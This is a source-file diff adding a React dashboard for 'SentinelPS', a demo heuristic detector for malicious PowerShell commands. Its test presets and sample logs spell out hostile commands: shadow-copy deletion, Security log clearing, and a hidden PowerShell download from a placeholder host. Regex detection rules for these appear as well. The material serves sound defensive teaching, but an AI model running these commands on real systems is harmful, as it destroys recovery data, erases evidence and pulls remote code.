@@ -1,0 +1,291 @@
+import { useMemo, useState } from 'react'
+import './App.css'
+
+type Verdict = 'CRITICAL' | 'HIGH' | 'BENIGN'
+type LogEntry = {
+  id: string
+  timestamp: string
+  pid: number
+  user: string
+  command: string
+  score: number
+  verdict: Verdict
+  mitre: string
+  action: string
+  details: string
+}
+type Finding = {
+  score: number
+  verdict: Verdict
+  category: string
+  technique: string
+  mitre: string
+  details: string
+  indicators: string[]
+}
+type Preset = { label: string; kind: 'threat' | 'safe'; command: string; description: string }
+
+const presets: Preset[] = [
+  { label: 'Shadow copy deletion', kind: 'threat', command: 'vssadmin.exe delete shadows /all /quiet', description: 'Recovery inhibition behavior often associated with ransomware.' },
+  { label: 'Clear security log', kind: 'threat', command: 'wevtutil.exe cl Security', description: 'Potential defense evasion by clearing a Windows event log.' },
+  { label: 'Remote script download', kind: 'threat', command: 'powershell -nop -w hidden -c (New-Object Net.WebClient).DownloadString("http://example.invalid/payload.ps1")', description: 'Hidden PowerShell and remote script retrieval indicators.' },
+  { label: 'Encoded command', kind: 'threat', command: 'powershell.exe -EncodedCommand SQBFAFgA', description: 'Encoded PowerShell can obscure intent and needs further inspection.' },
+  { label: 'Inspect processes', kind: 'safe', command: 'Get-Process | Where-Object {$_.CPU -gt 10}', description: 'Common administrative process query.' },
+  { label: 'List running services', kind: 'safe', command: "Get-Service | Where-Object {$_.Status -eq 'Running'}", description: 'Common administrative service query.' },
+  { label: 'Read recent system events', kind: 'safe', command: 'Get-WinEvent -LogName System -MaxEvents 10', description: 'Reads recent system events without clearing logs.' },
+]
+
+const initialLogs: LogEntry[] = [
+  { id: 'LOG-8821', timestamp: '2026-10-23 14:22:01', pid: 4928, user: 'SYSTEM\\svc_adm', command: 'vssadmin.exe delete shadows /all /quiet', score: 98, verdict: 'CRITICAL', mitre: 'T1490', action: 'SIMULATED BLOCK', details: 'Recovery inhibition pattern detected.' },
+  { id: 'LOG-8820', timestamp: '2026-10-23 14:21:48', pid: 1840, user: 'CORP\\jsmith', command: 'Get-Process | Where-Object {$_.CPU -gt 10}', score: 2, verdict: 'BENIGN', mitre: '—', action: 'MONITOR ONLY', details: 'Routine process resource query.' },
+  { id: 'LOG-8819', timestamp: '2026-10-23 14:20:12', pid: 8812, user: 'SYSTEM\\NetworkService', command: 'wevtutil.exe cl Security', score: 96, verdict: 'CRITICAL', mitre: 'T1070.001', action: 'SIMULATED BLOCK', details: 'Security event log clearing pattern detected.' },
+  { id: 'LOG-8818', timestamp: '2026-10-23 14:18:55', pid: 3012, user: 'CORP\\admin_p', command: "Get-Service | Where-Object {$_.Status -eq 'Running'}", score: 1, verdict: 'BENIGN', mitre: '—', action: 'MONITOR ONLY', details: 'Service status inspection.' },
+  { id: 'LOG-8817', timestamp: '2026-10-23 14:15:20', pid: 6104, user: 'CORP\\mwilson', command: 'powershell -nop -w hidden -c DownloadString(...)', score: 99, verdict: 'CRITICAL', mitre: 'T1105', action: 'SIMULATED BLOCK', details: 'Hidden remote script retrieval indicators detected.' },
+]
+
+function analyzeCommand(raw: string): Finding {
+  const command = raw.trim()
+  const lower = command.toLowerCase()
+  const indicators: string[] = []
+  if (!command) return { score: 0, verdict: 'BENIGN', category: 'EMPTY INPUT', technique: 'No command supplied', mitre: '—', details: 'Enter a command to run the local heuristic check.', indicators: [] }
+
+  let score = 4
+  let category = 'No known high-risk pattern'
+  let technique = 'No mapped technique'
+  let mitre = '—'
+  let details = 'No high-risk pattern matched the current demo rules.'
+
+  if (/vssadmin(?:\.exe)?/.test(lower) && /(delete\s+shadows|resize\s+shadowstorage)/.test(lower) || /delete\s+shadows/.test(lower)) {
+    score = 98; category = 'RECOVERY INHIBITION'; technique = 'Shadow copy deletion'; mitre = 'T1490'
+    details = 'Command matches a pattern commonly used to inhibit system recovery before or during ransomware activity.'
+    indicators.push('vssadmin', 'shadow-copy modification')
+  }
+  if (/wevtutil/.test(lower) && /\bcl\b|\bclear-log\b/.test(lower) || /clear-eventlog/.test(lower)) {
+    score = Math.max(score, 96); category = 'DEFENSE EVASION'; technique = 'Clear Windows event logs'; mitre = 'T1070.001'
+    details = 'Command appears to clear event logs, which may remove forensic evidence.'
+    indicators.push('event-log clearing')
+  }
+  if (/downloadstring|downloadfile|net\.webclient|invoke-webrequest|start-bitstransfer/.test(lower)) {
+    score = Math.max(score, 87); category = 'REMOTE CONTENT RETRIEVAL'; technique = 'Ingress tool transfer'; mitre = 'T1105'
+    details = 'Remote content retrieval was detected. Review the destination and execution chain; this can also be legitimate.'
+    indicators.push('network retrieval')
+  }
+  if (/(?:-encodedcommand|\s-enc(?:\s|$)|executionpolicy\s+bypass)/.test(lower)) {
+    score = Math.max(score, 82); category = 'OBFUSCATION / POLICY BYPASS'; technique = 'Obfuscated files or information'; mitre = 'T1027'
+    details = 'Encoded or policy-bypass arguments can conceal intent. This signal alone does not prove malicious activity.'
+    indicators.push('encoded or bypass argument')
+  }
+  if (/(?:-w(?:indowstyle)?\s+hidden|-windowstyle\s+hidden)/.test(lower)) {
+    score = Math.max(score, 65); indicators.push('hidden window')
+    if (category === 'No known high-risk pattern') { category = 'SUSPICIOUS EXECUTION'; technique = 'Hidden PowerShell window'; mitre = 'Review required'; details = 'Hidden execution is suspicious in some contexts, but can be used by legitimate automation.' }
+  }
+  if (/\b(remove-item|del|erase)\b/.test(lower) && /-recurse|\\windows\\|\\system32\\/.test(lower)) {
+    score = Math.max(score, 72); category = 'DESTRUCTIVE FILE OPERATION'; technique = 'Potential file deletion'; mitre = 'Review required'
+    details = 'A deletion command targets a potentially sensitive path or recursive scope. Validate before execution.'
+    indicators.push('recursive or sensitive-path deletion')
+  }
+
+  const verdict: Verdict = score >= 90 ? 'CRITICAL' : score >= 60 ? 'HIGH' : 'BENIGN'
+  if (verdict === 'BENIGN' && indicators.length === 0) {
+    score = Math.min(score, 15)
+    category = 'LOW-RISK / UNMATCHED'
+  }
+  return { score, verdict, category, technique, mitre, details, indicators: [...new Set(indicators)] }
+}
+
+function timeNow() {
+  return new Date().toLocaleString('sv-SE', { hour12: false }).replace('T', ' ').slice(0, 19)
+}
+
+function App() {
+  const [activeTab, setActiveTab] = useState<'evaluator' | 'telemetry' | 'architecture' | 'analytics'>('evaluator')
+  const [commandInput, setCommandInput] = useState(presets[0].command)
+  const [result, setResult] = useState<Finding>(() => analyzeCommand(presets[0].command))
+  const [logs, setLogs] = useState<LogEntry[]>(initialLogs)
+  const [filter, setFilter] = useState<'ALL' | Verdict>('ALL')
+  const [autoContainment, setAutoContainment] = useState(true)
+  const [notice, setNotice] = useState('Demo mode · no operating-system processes are modified')
+
+  const counts = useMemo(() => ({
+    total: logs.length,
+    critical: logs.filter((item) => item.verdict === 'CRITICAL').length,
+    benign: logs.filter((item) => item.verdict === 'BENIGN').length,
+    high: logs.filter((item) => item.verdict === 'HIGH').length,
+  }), [logs])
+
+  const runAnalysis = (value = commandInput) => {
+    const finding = analyzeCommand(value)
+    setCommandInput(value)
+    setResult(finding)
+    const isThreat = finding.verdict !== 'BENIGN'
+    const entry: LogEntry = {
+      id: `LOG-${Date.now().toString().slice(-6)}`,
+      timestamp: timeNow(),
+      pid: Math.floor(1000 + Math.random() * 8000),
+      user: 'DEMO\\InteractiveSession',
+      command: value.trim() || '(empty input)',
+      score: finding.score,
+      verdict: finding.verdict,
+      mitre: finding.mitre,
+      action: isThreat ? (autoContainment ? 'SIMULATED BLOCK' : 'REVIEW REQUIRED') : 'MONITOR ONLY',
+      details: finding.details,
+    }
+    setLogs((previous) => [entry, ...previous].slice(0, 100))
+    setNotice(isThreat ? (autoContainment ? 'Demo containment decision recorded. No process was terminated.' : 'Threat flagged for analyst review. No process was terminated.') : 'Low-risk result recorded in demo telemetry.')
+    setActiveTab('evaluator')
+  }
+
+  const filteredLogs = logs.filter((log) => filter === 'ALL' || log.verdict === filter)
+
+  return (
+    <div className="app-shell">
+      <header className="topbar">
+        <div className="brand">
+          <div className="brand-mark"><span>✦</span></div>
+          <div>
+            <div className="brand-title">Sentinel<span>PS</span></div>
+            <div className="brand-subtitle">POWERSHELL THREAT DETECTION LAB</div>
+          </div>
+        </div>
+        <div className="topbar-right">
+          <span className="demo-pill"><i /> DEMO ENVIRONMENT</span>
+          <span className="model-tag">HEURISTIC ENGINE · v1.0</span>
+        </div>
+      </header>
+
+      <main className="main">
+        <section className="page-heading">
+          <div>
+            <div className="eyebrow"><span className="eyebrow-line" /> SECURITY OPERATIONS CENTER</div>
+            <h1>PowerShell Threat <span>Detection Pipeline</span></h1>
+            <p>Inspect command patterns, review risk signals, and explore a simulated response workflow.</p>
+          </div>
+          <div className="status-card"><span className="status-dot" /><div><strong>LOCAL ANALYSIS READY</strong><small>Rules evaluated in your browser</small></div></div>
+        </section>
+
+        <section className="metrics-grid" aria-label="Telemetry summary">
+          <Metric label="Events in log" value={String(counts.total).padStart(2, '0')} icon="▤" tone="cyan" detail="Current demo session" />
+          <Metric label="Critical alerts" value={String(counts.critical).padStart(2, '0')} icon="⚠" tone="red" detail="Requires investigation" />
+          <Metric label="High-risk alerts" value={String(counts.high).padStart(2, '0')} icon="⌁" tone="amber" detail="Analyst review" />
+          <Metric label="Low-risk events" value={String(counts.benign).padStart(2, '0')} icon="✓" tone="green" detail="No known rule matched" />
+        </section>
+
+        <nav className="tabs" aria-label="Dashboard sections">
+          {([
+            ['evaluator', '⌘', 'Command evaluator'],
+            ['telemetry', '≋', 'Telemetry logs'],
+            ['architecture', '◇', 'Pipeline architecture'],
+            ['analytics', '▥', 'Rule analytics'],
+          ] as const).map(([key, icon, label]) => (
+            <button key={key} className={`tab ${activeTab === key ? 'active' : ''}`} onClick={() => setActiveTab(key)}>
+              <span>{icon}</span>{label}
+            </button>
+          ))}
+        </nav>
+
+        {activeTab === 'evaluator' && (
+          <div className="content-grid">
+            <section className="panel command-panel">
+              <PanelHeader eyebrow="01 / INPUT" title="Command evaluator" meta="LOCAL HEURISTICS" />
+              <div className="panel-body">
+                <label htmlFor="command" className="field-label">PowerShell command line</label>
+                <div className="terminal-input">
+                  <div className="terminal-top"><span className="terminal-lights"><i /><i /><i /></span><span>PS · COMMAND INSPECTOR</span><span className="terminal-live">READY</span></div>
+                  <div className="input-wrap"><span className="prompt">PS&gt;</span><textarea id="command" value={commandInput} onChange={(event) => setCommandInput(event.target.value)} rows={4} placeholder="Paste a PowerShell command for analysis…" spellCheck={false} /></div>
+                </div>
+                <div className="input-actions"><span className="muted">{commandInput.length} characters</span><button className="primary-btn" onClick={() => runAnalysis()}><span>⌕</span> Analyze command</button></div>
+                <div className="section-divider"><span>QUICK TEST CASES</span><i /></div>
+                <div className="preset-list">
+                  {presets.map((preset) => (
+                    <button className="preset" key={preset.label} onClick={() => runAnalysis(preset.command)}>
+                      <span className={`preset-icon ${preset.kind}`}>{preset.kind === 'threat' ? '!' : '✓'}</span>
+                      <span className="preset-copy"><strong>{preset.label}</strong><small>{preset.description}</small></span>
+                      <span className="preset-arrow">↗</span>
+                    </button>
+                  ))}
+                </div>
+              </div>
+            </section>
+
+            <div className="right-stack">
+              <section className="panel result-panel">
+                <PanelHeader eyebrow="02 / ASSESSMENT" title="Detection result" meta="RULE MATCH" />
+                <div className="panel-body">
+                  <div className={`verdict-card ${result.verdict.toLowerCase()}`}>
+                    <div className="verdict-top"><span className="verdict-icon">{result.verdict === 'BENIGN' ? '✓' : '!'}</span><span className="verdict-label">{result.verdict === 'BENIGN' ? 'LOW RISK' : `${result.verdict} RISK`}</span><span className="score-label">RISK SCORE</span></div>
+                    <div className="score-row"><strong>{result.score}<small>/100</small></strong><div className="score-track"><i style={{ width: `${result.score}%` }} /></div></div>
+                    <h3>{result.category}</h3><p>{result.details}</p>
+                  </div>
+                  <div className="result-details">
+                    <Detail label="Technique" value={result.technique} />
+                    <Detail label="MITRE ATT&CK" value={result.mitre} mono />
+                    <Detail label="Rule signals" value={result.indicators.length ? result.indicators.join(', ') : 'No high-risk indicators'} />
+                  </div>
+                  <div className="disclaimer"><span>ⓘ</span><p>This is a demonstration ruleset, not a trained ML model. A low score does not prove a command is safe.</p></div>
+                </div>
+              </section>
+              <section className="panel response-panel">
+                <PanelHeader eyebrow="03 / RESPONSE" title="SOAR response simulation" meta="MANUAL CONTROL" />
+                <div className="panel-body">
+                  <div className="response-setting"><div><strong>Auto-containment mode</strong><small>Record a simulated block for flagged commands</small></div><button role="switch" aria-checked={autoContainment} className={`switch ${autoContainment ? 'on' : ''}`} onClick={() => setAutoContainment((enabled) => !enabled)}><i /></button></div>
+                  <div className="response-state"><span className={result.verdict === 'BENIGN' ? 'state-green' : 'state-red'}>{result.verdict === 'BENIGN' ? '●' : '▲'}</span><div><strong>{result.verdict === 'BENIGN' ? 'No rule triggered' : autoContainment ? 'Simulated containment' : 'Analyst review required'}</strong><small>{result.verdict === 'BENIGN' ? 'Continue monitoring in a real environment.' : 'No command is executed or terminated by this dashboard.'}</small></div></div>
+                  <div className="notice-line">{notice}</div>
+                </div>
+              </section>
+            </div>
+          </div>
+        )}
+
+        {activeTab === 'telemetry' && (
+          <section className="panel">
+            <PanelHeader eyebrow="LIVE SESSION / EVENTS" title="Telemetry & response log" meta={`${filteredLogs.length} EVENTS`} />
+            <div className="table-tools"><div className="filter-group">{(['ALL', 'CRITICAL', 'HIGH', 'BENIGN'] as const).map((value) => <button key={value} onClick={() => setFilter(value)} className={`filter-btn ${filter === value ? 'selected' : ''}`}>{value}</button>)}</div><button className="secondary-btn" onClick={() => { setLogs([]); setNotice('Telemetry cleared for this browser session.') }}>Clear session log</button></div>
+            <div className="table-wrap"><table><thead><tr><th>EVENT / TIME</th><th>COMMAND</th><th>RISK</th><th>MITRE ID</th><th>RESPONSE</th></tr></thead><tbody>{filteredLogs.map((log) => <tr key={log.id}><td><strong className="log-id">{log.id}</strong><small className="table-sub">{log.timestamp}</small></td><td><code className="command-cell">{log.command}</code><small className="table-sub">{log.user} · PID {log.pid}</small></td><td><span className={`risk-badge ${log.verdict.toLowerCase()}`}>{log.verdict} · {log.score}</span></td><td><code>{log.mitre}</code></td><td><span className={log.verdict === 'BENIGN' ? 'action-safe' : 'action-block'}>{log.action}</span><small className="table-sub">{log.details}</small></td></tr>)}</tbody></table>{filteredLogs.length === 0 && <div className="empty-state">No events match this filter.</div>}</div>
+          </section>
+        )}
+
+        {activeTab === 'architecture' && (
+          <section className="panel architecture-panel">
+            <PanelHeader eyebrow="SYSTEM DESIGN" title="Four-stage detection pipeline" meta="REFERENCE ARCHITECTURE" />
+            <div className="architecture-grid">
+              <Stage number="01" icon="⌘" title="Command collection" description="Collect PowerShell command-line telemetry from approved endpoint logging sources." tags={['Script Block Logging', 'Event forwarding']} />
+              <Stage number="02" icon="⌕" title="Normalization" description="Normalize whitespace, tokenize arguments, and extract suspicious behavior indicators." tags={['Tokenization', 'Feature extraction']} />
+              <Stage number="03" icon="◈" title="Risk assessment" description="Evaluate explainable rules or a separately trained and validated model against features." tags={['Rules / ML model', 'Risk score']} />
+              <Stage number="04" icon="⛨" title="Response & audit" description="Send alerts to a reviewed SOAR workflow, log the decision, and preserve evidence." tags={['Analyst approval', 'Audit trail']} />
+            </div>
+            <div className="architecture-note"><strong>Current project status</strong><p>Stages are represented as a dashboard demo. This ZIP does not include an integrated Python inference API, trained model artifact, endpoint sensor, or real SOAR connector.</p></div>
+          </section>
+        )}
+
+        {activeTab === 'analytics' && (
+          <div className="analytics-grid">
+            <section className="panel"><PanelHeader eyebrow="RULE COVERAGE" title="Detection categories" meta="CURRENT DEMO RULES" /><div className="panel-body bars">
+              {[['Recovery inhibition', 'T1490', 98], ['Event log clearing', 'T1070.001', 96], ['Remote content retrieval', 'T1105', 87], ['Encoded / bypass args', 'T1027', 82], ['Hidden execution', 'Review', 65]].map(([name, technique, score]) => <div className="bar-item" key={String(name)}><div><strong>{name}</strong><span>{technique}</span></div><div className="bar-track"><i style={{ width: `${Number(score)}%` }} /></div><small>{score}/100 example score</small></div>)}
+            </div></section>
+            <section className="panel"><PanelHeader eyebrow="MODEL TRANSPARENCY" title="What this prototype does" meta="READ BEFORE DEPLOYMENT" /><div className="panel-body checklist">
+              <div><span className="check yes">✓</span><p><strong>Explainable pattern matching</strong><small>Local rules look for a small set of suspicious command patterns.</small></p></div>
+              <div><span className="check yes">✓</span><p><strong>Session telemetry</strong><small>New analysis results are kept in browser memory during this session.</small></p></div>
+              <div><span className="check no">!</span><p><strong>No trained classifier connected</strong><small>Scores are hand-authored heuristic values, not model confidence.</small></p></div>
+              <div><span className="check no">!</span><p><strong>No live endpoint response</strong><small>Containment is simulated; the dashboard does not kill processes.</small></p></div>
+            </div></section>
+          </div>
+        )}
+        <footer className="footer"><span>SentinelPS <b>·</b> PowerShell Detection Lab</span><span>LOCAL DEMO ONLY <i /> NO LIVE RESPONSE ACTIONS</span></footer>
+      </main>
+    </div>
+  )
+}
+
+function Metric({ label, value, icon, tone, detail }: { label: string; value: string; icon: string; tone: string; detail: string }) {
+  return <div className="metric-card"><div className="metric-top"><span>{label}</span><span className={`metric-icon ${tone}`}>{icon}</span></div><div className="metric-value">{value}</div><div className="metric-detail"><i className={tone} />{detail}</div></div>
+}
+function PanelHeader({ eyebrow, title, meta }: { eyebrow: string; title: string; meta: string }) {
+  return <div className="panel-header"><div><span className="panel-eyebrow">{eyebrow}</span><h2>{title}</h2></div><span className="panel-meta">{meta}</span></div>
+}
+function Detail({ label, value, mono = false }: { label: string; value: string; mono?: boolean }) {
+  return <div className="detail-row"><span>{label}</span><strong className={mono ? 'mono' : ''}>{value}</strong></div>
+}
+function Stage({ number, icon, title, description, tags }: { number: string; icon: string; title: string; description: string; tags: string[] }) {
+  return <article className="stage-card"><div className="stage-top"><span className="stage-icon">{icon}</span><span className="stage-number">STAGE {number}</span></div><h3>{title}</h3><p>{description}</p><div className="stage-tags">{tags.map((tag) => <span key={tag}>{tag}</span>)}</div></article>
+}
+export default App
